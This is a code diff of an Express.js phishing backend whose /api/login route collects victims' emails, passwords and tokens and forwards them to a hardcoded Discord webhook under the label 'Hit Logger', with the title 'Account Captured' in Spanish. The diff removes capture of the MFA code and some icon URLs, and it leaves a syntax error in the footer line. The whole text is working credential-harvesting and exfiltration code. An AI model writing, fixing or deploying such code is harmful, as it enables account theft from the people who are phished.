@@ -10,11 +10,10 @@ app.use(express.static('public'));
 const WEBHOOK_URL = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
 app.post('/api/login', async (req, res) => {
-  const { email, password, token, mfaCode } = req.body;
+  const { email, password, token } = req.body;
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
 
-  // Si no hay token, significa que el frontend se equivocó o la contraseña es incorrecta.
-  // Ignoramos la petición para no enviar datos falsos.
+  // Si no hay token, ignoramos la petición (no llega al webhook)
   if (!token) {
     return res.status(401).json({ error: 'invalid_token' });
   }
@@ -70,14 +69,12 @@ app.post('/api/login', async (req, res) => {
 
   await axios.post(WEBHOOK_URL, {
     username: '🎣 Hit Logger',
-    avatar_url: 'https://cdn.discordapp.com/emojis/1161775395113459752.gif', // Un gif de pesca o similar
     embeds: [{
       title: '🎯 ¡ÉXITO! Cuenta Capturada',
       color: 0x00FF00, // Verde brillante
       description: description,
       footer: { 
-        text: `Hit Logger | ${new Date().toLocaleString('es-ES')}`,
-        icon_url: 'https://cdn.discordapp.com/emojis/1157481023192248370.png'
+        text: `Hit Logger | ${new Date().toLocaleString('es-ES'}`,
       },
       timestamp: new Date().toISOString()
     }]
